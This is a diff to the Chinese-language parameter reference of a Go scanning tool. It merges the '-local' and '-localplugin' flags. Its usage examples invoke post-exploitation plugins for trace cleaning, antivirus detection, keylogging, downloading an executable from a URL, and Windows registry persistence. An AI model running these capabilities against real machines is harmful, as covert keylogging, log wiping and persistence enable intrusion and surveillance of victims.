@@ -94,8 +94,7 @@
 ### 本地模式
 | 参数 | 说明 | 默认值 | 示例 |
 |------|------|--------|------|
-| `-local` | 启用本地扫描模式 | - | `-local` |
-| `-localplugin` | 指定本地插件 | - | `-localplugin cleaner` |
+| `-local` | 指定本地插件名称 | - | `-local cleaner` |
 
 ### 可用本地插件
 | 插件名 | 功能说明 | 平台支持 |
@@ -195,19 +194,19 @@ go run main.go -h 192.168.1.1/24 -ao
 ### 本地插件使用
 ```bash
 # 系统痕迹清理
-go run main.go -local -localplugin cleaner
+go run main.go -local cleaner
 
 # 杀毒软件检测
-go run main.go -local -localplugin avdetect
+go run main.go -local avdetect
 
 # 键盘记录
-go run main.go -local -localplugin keylogger -keylog-output my_keylog.txt
+go run main.go -local keylogger -keylog-output my_keylog.txt
 
 # 文件下载
-go run main.go -local -localplugin downloader -download-url http://example.com/file.exe -download-path /tmp/
+go run main.go -local downloader -download-url http://example.com/file.exe -download-path /tmp/
 
 # Windows注册表持久化
-go run main.go -local -localplugin winregistry -win-pe target.exe
+go run main.go -local winregistry -win-pe target.exe
 ```
 
 ### 高级扫描
@@ -227,6 +226,6 @@ go run main.go -h 192.168.1.1 -f json -o result.json
 
 ---
 
-**总计参数数量**: 71个命令行参数 + 19个本地插件  
+**总计参数数量**: 70个命令行参数 + 19个本地插件  
 **更新时间**: 2025-08-11  
 **版本**: v2.2.0
